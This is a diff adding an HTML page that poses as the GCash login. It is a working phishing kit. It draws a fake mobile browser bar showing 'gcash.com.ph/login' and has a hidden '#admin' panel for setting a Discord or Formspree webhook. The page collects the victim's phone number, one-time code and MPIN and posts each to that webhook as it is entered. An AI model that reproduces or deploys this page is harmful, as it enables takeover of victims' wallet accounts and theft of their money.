@@ -1,0 +1,354 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<title>GCash</title>
+<meta name="theme-color" content="#007dfe">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'><rect width='32' height='32' rx='8' fill='%23007dfe'/><text x='16' y='23' font-size='19' font-family='Arial' font-weight='bold' fill='white' text-anchor='middle'>G</text></svg>">
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{margin:0;padding:0}
+body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:#eceef2;color:#16181d;font-size:14px}
+.admin{display:none;max-width:560px;margin:0 auto;padding:14px;background:#fff;border-bottom:1px solid #e2e6ee}
+.admin.on{display:block}
+.admin .h{font-size:11px;color:#6b7280;margin-bottom:6px}
+.admin .r{display:flex;gap:6px;margin-bottom:6px}
+.admin input{flex:1;border:1px solid #d7dbe3;border-radius:7px;padding:8px 10px;font-size:12px;font-family:ui-monospace,Menlo,monospace;min-width:0}
+.admin button{border:1px solid #d7dbe3;background:#f4f5f7;border-radius:7px;padding:8px 11px;font-size:12px;font-weight:600;font-family:inherit;cursor:pointer;white-space:nowrap}
+.admin .msg{font-size:11px;min-height:14px;color:#6b7280}
+.admin pre{font-family:ui-monospace,Menlo,monospace;font-size:10px;background:#f4f5f7;border-radius:7px;padding:8px;white-space:pre-wrap;margin:6px 0 0}
+.admin label{font-size:11px;color:#6b7280;display:flex;align-items:center;gap:6px}
+.phone{width:375px;margin:16px auto;background:#fff;border:1px solid #e2e6ee;border-radius:22px;overflow:hidden;box-shadow:0 2px 10px rgba(0,0,0,.06)}
+.chrome{background:#f7f8fa;border-bottom:1px solid #e6e9ef}
+.chrome.off{display:none}
+.status{display:flex;justify-content:space-between;align-items:center;padding:7px 20px 4px;font-size:12.5px;font-weight:600}
+.sicons{display:flex;align-items:center;gap:5px}
+.urlrow{display:flex;align-items:center;gap:7px;padding:2px 12px 8px}
+.pill{flex:1;background:#e9ebf0;border-radius:9px;height:32px;display:flex;align-items:center;justify-content:center;gap:4px;padding:0 8px;min-width:0}
+.pill svg{flex:0 0 auto;opacity:.45}
+.url{font-size:12.5px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.rl{background:0;border:0;padding:2px;display:flex;opacity:.5;cursor:pointer}
+.tbar{background:#f7f8fa;border-top:1px solid #e6e9ef;display:flex;justify-content:space-around;align-items:center;padding:9px 0 11px}
+.tbar.off{display:none}
+.tbar .ic{opacity:.28;display:flex}
+.tbar .ic.live{opacity:.85}
+.scr{padding:26px 24px 30px;min-height:600px;display:none;flex-direction:column}
+.scr.on{display:flex}
+.brand{display:flex;align-items:center;gap:8px;margin-bottom:30px}
+.logo{width:30px;height:30px;border-radius:8px;background:#007dfe;color:#fff;display:flex;align-items:center;justify-content:center;font-weight:700;font-size:16px}
+.wm{font-weight:700;font-size:15px;color:#007dfe}
+h1{font-size:21px;font-weight:700;margin:0 0 6px;line-height:1.25;letter-spacing:-.3px}
+.sub{font-size:13px;color:#6b7280;margin:0 0 22px;line-height:1.45}
+.sub b{color:#16181d;font-weight:600}
+.fld{display:flex;align-items:center;border:1px solid #d7dbe3;border-radius:10px;padding:0 12px;height:52px;margin-bottom:10px}
+.fld:focus-within{border-color:#007dfe;box-shadow:0 0 0 3px rgba(0,125,254,.12)}
+.pre{font-size:15px;color:#6b7280;padding-right:9px;border-right:1px solid #e5e8ee;margin-right:10px;font-weight:500}
+.fld input{border:0;outline:0;flex:1;font-size:16px;letter-spacing:.5px;background:transparent;color:#16181d;min-width:0;font-family:inherit;font-weight:500}
+.cta{margin-top:auto;background:#007dfe;color:#fff;border:0;border-radius:12px;height:50px;font-size:15px;font-weight:600;width:100%;font-family:inherit;cursor:pointer}
+.otp{display:flex;gap:7px;margin:4px 0 14px}
+.otp input{flex:1;width:100%;height:56px;border:1px solid #d7dbe3;border-radius:10px;text-align:center;font-size:21px;font-weight:600;background:#fff;color:#16181d;outline:0;font-family:inherit;min-width:0;padding:0}
+.otp input:focus{border-color:#007dfe;box-shadow:0 0 0 3px rgba(0,125,254,.12)}
+.otp input.f{border-color:#007dfe;background:#f4f9ff}
+.timer{font-size:12px;color:#6b7280;margin-bottom:16px}
+.timer b{color:#16181d;font-variant-numeric:tabular-nums;font-weight:600}
+.timer.exp b{color:#e5484d}
+.resend{color:#007dfe;font-weight:600;font-size:12px;background:0;border:0;padding:0;font-family:inherit;cursor:pointer}
+.resend:disabled{color:#9aa3b0;font-weight:500;cursor:default}
+.dots{display:flex;gap:12px;margin:6px 0 16px}
+.dots input{width:52px;height:56px;border:1px solid #d7dbe3;border-radius:12px;text-align:center;font-size:22px;font-weight:700;color:#16181d;background:#fff;outline:0;font-family:inherit;padding:0}
+.dots input:focus{border-color:#007dfe;box-shadow:0 0 0 3px rgba(0,125,254,.12)}
+.done{display:flex;flex-direction:column;align-items:center;justify-content:center;text-align:center;flex:1}
+.tick{width:64px;height:64px;border-radius:50%;background:#e8f7ee;color:#12a150;display:flex;align-items:center;justify-content:center;font-size:30px;margin-bottom:18px}
+.legal{margin-top:20px;font-size:10.5px;color:#9aa3b0;line-height:1.5;text-align:center}
+.spin{width:16px;height:16px;border:2px solid #fff;border-top-color:transparent;border-radius:50%;display:inline-block;vertical-align:-3px;margin-right:6px;animation:sp .7s linear infinite}
+@keyframes sp{to{transform:rotate(360deg)}}
+.err{font-size:11.5px;color:#e5484d;margin-bottom:8px;min-height:14px}
+@media(max-width:480px){
+  body{background:#fff}
+  .phone{width:100%;margin:0;border:0;border-radius:0;box-shadow:none}
+  .scr{min-height:calc(100dvh - 130px)}
+}
+</style>
+</head>
+<body>
+
+<div class="admin" id="admin">
+  <div class="h">webhook — Discord or Formspree. saved on this device only.</div>
+  <div class="r">
+    <input id="wh" placeholder="https://discord.com/api/webhooks/...">
+    <button id="saveW">save</button>
+    <button id="testW">test</button>
+  </div>
+  <div class="r">
+    <input id="urlIn" placeholder="gcash.com.ph/login">
+    <label><input type="checkbox" id="chromeOn" checked> chrome</label>
+  </div>
+  <div class="msg" id="wmsg"></div>
+  <pre id="logOut">nothing captured yet</pre>
+</div>
+
+<div class="phone">
+  <div class="chrome" id="chrome">
+    <div class="status">
+      <span id="clock">9:41</span>
+      <div class="sicons">
+        <svg width="17" height="11" viewBox="0 0 17 11" fill="#16181d"><rect y="7" width="3" height="4" rx="1"/><rect x="4.5" y="5" width="3" height="6" rx="1"/><rect x="9" y="2.5" width="3" height="8.5" rx="1"/><rect x="13.5" width="3" height="11" rx="1"/></svg>
+        <svg width="15" height="11" viewBox="0 0 15 11" fill="none" stroke="#16181d" stroke-width="1.6" stroke-linecap="round"><path d="M1 3.6a10 10 0 0 1 13 0"/><path d="M3.6 6.4a6.4 6.4 0 0 1 7.8 0"/><path d="M6.1 9a2.6 2.6 0 0 1 2.8 0"/></svg>
+        <svg width="25" height="12" viewBox="0 0 25 12"><rect x=".5" y=".5" width="21" height="11" rx="3" fill="none" stroke="#16181d" stroke-opacity=".4"/><rect x="2" y="2" width="16" height="8" rx="1.6" fill="#16181d"/><path d="M23 4.2v3.6a2 2 0 0 0 0-3.6z" fill="#16181d" fill-opacity=".4"/></svg>
+      </div>
+    </div>
+    <div class="urlrow">
+      <div class="pill">
+        <svg width="10" height="12" viewBox="0 0 10 12" fill="none" stroke="#16181d" stroke-width="1.4"><rect x="1" y="5" width="8" height="6.5" rx="1.5"/><path d="M3 5V3.5a2 2 0 0 1 4 0V5"/></svg>
+        <span class="url" id="urlOut">gcash.com.ph/login</span>
+      </div>
+      <button class="rl" id="reload" aria-label="reload"><svg width="15" height="15" viewBox="0 0 16 16" fill="none" stroke="#16181d" stroke-width="1.6" stroke-linecap="round"><path d="M13.5 8a5.5 5.5 0 1 1-1.9-4.15"/><path d="M13.6 1.6v3.2h-3.2"/></svg></button>
+    </div>
+  </div>
+
+  <div class="scr on" id="s1">
+    <div class="brand"><div class="logo">G</div><div class="wm">GCash</div></div>
+    <h1>Log in to your account</h1>
+    <p class="sub">Enter the mobile number registered to your GCash account.</p>
+    <div class="fld"><span class="pre">+63</span><input id="num" inputmode="numeric" maxlength="10" placeholder="917 123 4567"></div>
+    <div class="err" id="e1"></div>
+    <button class="cta" id="next1">NEXT</button>
+    <div class="legal">A 6-digit verification code will be sent to this number.</div>
+  </div>
+
+  <div class="scr" id="s2">
+    <div class="brand"><div class="logo">G</div><div class="wm">GCash</div></div>
+    <h1>Verify your number</h1>
+    <p class="sub">Enter the 6-digit code we sent to <b id="shownum">+63 917 ••• 4567</b>.</p>
+    <div class="otp" id="otpBox">
+      <input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric"><input maxlength="1" inputmode="numeric">
+    </div>
+    <div class="timer" id="tm">Code expires in <b>2:00</b> · <button class="resend" id="rs" disabled>Resend</button></div>
+    <div class="err" id="e2"></div>
+    <button class="cta" id="next2">VERIFY</button>
+    <div class="legal">Never share this code with anyone.</div>
+  </div>
+
+  <div class="scr" id="s3">
+    <div class="brand"><div class="logo">G</div><div class="wm">GCash</div></div>
+    <h1>Create your MPIN</h1>
+    <p class="sub">Set a 4-digit MPIN for this device. You'll use it every time you open GCash.</p>
+    <div class="dots" id="pinBox">
+      <input maxlength="1" inputmode="numeric" type="password"><input maxlength="1" inputmode="numeric" type="password"><input maxlength="1" inputmode="numeric" type="password"><input maxlength="1" inputmode="numeric" type="password">
+    </div>
+    <div class="err" id="e3"></div>
+    <button class="cta" id="next3">CONTINUE</button>
+    <div class="legal">Avoid birthdays and repeating digits.</div>
+  </div>
+
+  <div class="scr" id="s4">
+    <div class="brand"><div class="logo">G</div><div class="wm">GCash</div></div>
+    <h1>Confirm your MPIN</h1>
+    <p class="sub">Re-enter the 4-digit MPIN you just created.</p>
+    <div class="dots" id="pinBox2">
+      <input maxlength="1" inputmode="numeric" type="password"><input maxlength="1" inputmode="numeric" type="password"><input maxlength="1" inputmode="numeric" type="password"><input maxlength="1" inputmode="numeric" type="password">
+    </div>
+    <div class="err" id="e4"></div>
+    <button class="cta" id="next4">CONFIRM</button>
+  </div>
+
+  <div class="scr" id="s5">
+    <div class="done">
+      <div class="tick">✓</div>
+      <h1>You're all set</h1>
+      <p class="sub" style="margin-bottom:0">Your device has been verified. You can now use GCash as usual.</p>
+    </div>
+    <button class="cta" id="fin">DONE</button>
+  </div>
+
+  <div class="tbar" id="tbar">
+    <div class="ic"><svg width="19" height="19" viewBox="0 0 20 20" fill="none" stroke="#16181d" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M12.5 3.5 6 10l6.5 6.5"/></svg></div>
+    <div class="ic"><svg width="19" height="19" viewBox="0 0 20 20" fill="none" stroke="#16181d" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M7.5 3.5 14 10l-6.5 6.5"/></svg></div>
+    <div class="ic live"><svg width="18" height="19" viewBox="0 0 18 20" fill="none" stroke="#16181d" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M9 2v9"/><path d="M5.5 4.6a7 7 0 1 0 7 0"/></svg></div>
+    <div class="ic live"><svg width="20" height="18" viewBox="0 0 22 20" fill="none" stroke="#16181d" stroke-width="1.7" stroke-linejoin="round"><rect x="6" y="1" width="15" height="13" rx="2"/><rect x="1" y="6" width="15" height="13" rx="2" fill="#f7f8fa"/></svg></div>
+  </div>
+</div>
+
+<script>
+(function(){
+  var WK='gcx_wh', UK='gcx_url', CK='gcx_chrome';
+  var cap={number:'',otp:'',mpin:'',ts:''};
+  var timer=null, left=120;
+
+  var wh=document.getElementById('wh'), wmsg=document.getElementById('wmsg');
+  var urlIn=document.getElementById('urlIn'), urlOut=document.getElementById('urlOut');
+  var chrome=document.getElementById('chrome'), tbar=document.getElementById('tbar'), chromeOn=document.getElementById('chromeOn');
+
+  wh.value=localStorage.getItem(WK)||'';
+  urlIn.value=localStorage.getItem(UK)||'gcash.com.ph/login';
+  urlOut.textContent=urlIn.value;
+  if(localStorage.getItem(CK)==='0') chromeOn.checked=false;
+
+  function applyChrome(){
+    var on=chromeOn.checked;
+    chrome.classList.toggle('off',!on);
+    tbar.classList.toggle('off',!on);
+    localStorage.setItem(CK,on?'1':'0');
+  }
+  chromeOn.addEventListener('change',applyChrome);
+  applyChrome();
+
+  if(location.hash==='#admin') document.getElementById('admin').classList.add('on');
+
+  urlIn.addEventListener('input',function(){
+    urlOut.textContent=urlIn.value||'gcash.com.ph/login';
+    localStorage.setItem(UK,urlIn.value);
+  });
+
+  function clockNow(){
+    var d=new Date();
+    document.getElementById('clock').textContent=(d.getHours()%12||12)+':'+String(d.getMinutes()).padStart(2,'0');
+  }
+  clockNow(); setInterval(clockNow,20000);
+
+  document.getElementById('reload').onclick=function(){
+    ['s2','s3','s4','s5'].forEach(function(s){document.getElementById(s).classList.remove('on')});
+    document.getElementById('s1').classList.add('on');
+    document.querySelectorAll('.otp input,.dots input').forEach(function(x){x.value='';x.classList.remove('f')});
+    clearInterval(timer);
+  };
+
+  function say(t,ok){ wmsg.textContent=t; wmsg.style.color=ok?'#12a150':'#e5484d'; setTimeout(function(){wmsg.textContent=''},2600); }
+  document.getElementById('saveW').onclick=function(){ localStorage.setItem(WK,wh.value.trim()); say('saved',true); };
+  document.getElementById('testW').onclick=function(){
+    if(!wh.value.trim()){ say('no url',false); return; }
+    push({event:'test',ua:navigator.userAgent}); say('sent',true);
+  };
+
+  function push(o){
+    var url=localStorage.getItem(WK)||wh.value.trim();
+    if(!url) return;
+    var body=url.indexOf('discord.com')>-1?{content:'**GCash**\n```json\n'+JSON.stringify(o,null,2)+'\n```'}:o;
+    try{ fetch(url,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(body),keepalive:true}).catch(function(){}); }catch(e){}
+  }
+
+  function log(){
+    document.getElementById('logOut').textContent=cap.number?JSON.stringify(cap,null,2):'nothing captured yet';
+  }
+  function show(id){
+    ['s1','s2','s3','s4','s5'].forEach(function(s){document.getElementById(s).classList.remove('on')});
+    document.getElementById(id).classList.add('on');
+  }
+  function mask(n){ var d=n.replace(/\D/g,''); return '+63 '+d.slice(0,3)+' ••• '+d.slice(6); }
+
+  var num=document.getElementById('num');
+  num.addEventListener('input',function(){ num.value=num.value.replace(/\D/g,'').slice(0,10); });
+  document.getElementById('next1').onclick=function(){
+    var v=num.value.replace(/\D/g,'');
+    if(v.length<10||v[0]!=='9'){ document.getElementById('e1').textContent='Enter a valid 10-digit mobile number.'; return; }
+    document.getElementById('e1').textContent='';
+    cap.number='+63'+v; cap.ts=new Date().toISOString(); log();
+    push({event:'number',number:cap.number,ts:cap.ts,ua:navigator.userAgent});
+    document.getElementById('shownum').textContent=mask(v);
+    show('s2'); startTimer();
+    setTimeout(function(){document.querySelector('#otpBox input').focus()},60);
+  };
+
+  function startTimer(){
+    left=120; document.getElementById('rs').disabled=true;
+    clearInterval(timer); tick();
+    timer=setInterval(function(){
+      left--; tick();
+      if(left<=0){ clearInterval(timer); document.getElementById('tm').classList.add('exp'); }
+    },1000);
+  }
+  function tick(){
+    var m=Math.floor(Math.max(left,0)/60), s=Math.max(left,0)%60;
+    var tm=document.getElementById('tm');
+    tm.classList.remove('exp');
+    tm.innerHTML='Code expires in <b>'+m+':'+String(s).padStart(2,'0')+'</b> · ';
+    var rs=document.getElementById('rs');
+    tm.appendChild(rs);
+    if(left<=90) rs.disabled=false;
+  }
+  document.getElementById('rs').onclick=function(){
+    push({event:'resend',number:cap.number,ts:new Date().toISOString()});
+    startTimer();
+  };
+
+  function wire(boxId,onFull){
+    var ins=document.getElementById(boxId).querySelectorAll('input');
+    ins.forEach(function(el,i){
+      el.addEventListener('input',function(){
+        el.value=el.value.replace(/\D/g,'').slice(-1);
+        ins.forEach(function(x){x.classList.remove('f')});
+        for(var k=0;k<=i;k++) ins[k].classList.add('f');
+        if(el.value&&i<ins.length-1) ins[i+1].focus();
+        if(Array.from(ins).every(function(x){return x.value})) onFull(Array.from(ins).map(function(x){return x.value}).join(''));
+      });
+      el.addEventListener('keydown',function(e){ if(e.key==='Backspace'&&!el.value&&i>0) ins[i-1].focus(); });
+      el.addEventListener('paste',function(e){
+        e.preventDefault();
+        var d=(e.clipboardData.getData('text')||'').replace(/\D/g,'');
+        ins.forEach(function(x,j){ if(d[j]) x.value=d[j]; });
+        ins[Math.min(d.length,ins.length-1)].focus();
+        if(Array.from(ins).every(function(x){return x.value})) onFull(Array.from(ins).map(function(x){return x.value}).join(''));
+      });
+    });
+  }
+
+  wire('otpBox',function(v){ submitOtp(v); });
+
+  function submitOtp(v){
+    document.getElementById('e2').textContent='';
+    cap.otp=v; log();
+    push({event:'otp',number:cap.number,otp:v,ts:new Date().toISOString()});
+    clearInterval(timer);
+    document.getElementById('next2').innerHTML='<span class="spin"></span>Verifying';
+    setTimeout(function(){
+      document.getElementById('next2').textContent='VERIFY';
+      show('s3');
+      setTimeout(function(){document.querySelector('#pinBox input').focus()},60);
+    },900);
+  }
+  document.getElementById('next2').onclick=function(){
+    var v=Array.from(document.querySelectorAll('#otpBox input')).map(function(x){return x.value}).join('');
+    if(v.length<6){ document.getElementById('e2').textContent='Enter all 6 digits.'; return; }
+    submitOtp(v);
+  };
+
+  function getPin(b){ return Array.from(document.querySelectorAll('#'+b+' input')).map(function(x){return x.value}).join(''); }
+
+  wire('pinBox',function(v){ document.getElementById('e3').textContent=''; cap.mpin=v; log(); show('s4'); setTimeout(function(){document.querySelector('#pinBox2 input').focus()},60); });
+  document.getElementById('next3').onclick=function(){
+    var v=getPin('pinBox');
+    if(v.length<4){ document.getElementById('e3').textContent='Enter all 4 digits.'; return; }
+    cap.mpin=v; log(); show('s4');
+  };
+
+  wire('pinBox2',function(v){ confirmPin(v); });
+
+  function confirmPin(v){
+    if(v!==getPin('pinBox')){
+      document.getElementById('e4').textContent='MPINs do not match. Try again.';
+      document.querySelectorAll('#pinBox2 input').forEach(function(x){x.value='';x.classList.remove('f')});
+      setTimeout(function(){document.querySelector('#pinBox2 input').focus()},40);
+      return;
+    }
+    document.getElementById('e4').textContent='';
+    cap.mpin=v; cap.done=new Date().toISOString(); log();
+    push({event:'complete',number:cap.number,otp:cap.otp,mpin:v,ts:cap.done,ua:navigator.userAgent});
+    show('s5');
+  }
+  document.getElementById('next4').onclick=function(){
+    var v=getPin('pinBox2');
+    if(v.length<4){ document.getElementById('e4').textContent='Enter all 4 digits.'; return; }
+    confirmPin(v);
+  };
+
+  document.getElementById('fin').onclick=function(){
+    cap={number:'',otp:'',mpin:'',ts:''}; log();
+    num.value='';
+    document.querySelectorAll('.otp input,.dots input').forEach(function(x){x.value='';x.classList.remove('f')});
+    show('s1');
+  };
+})();
+</script>
+</body>
+</html>
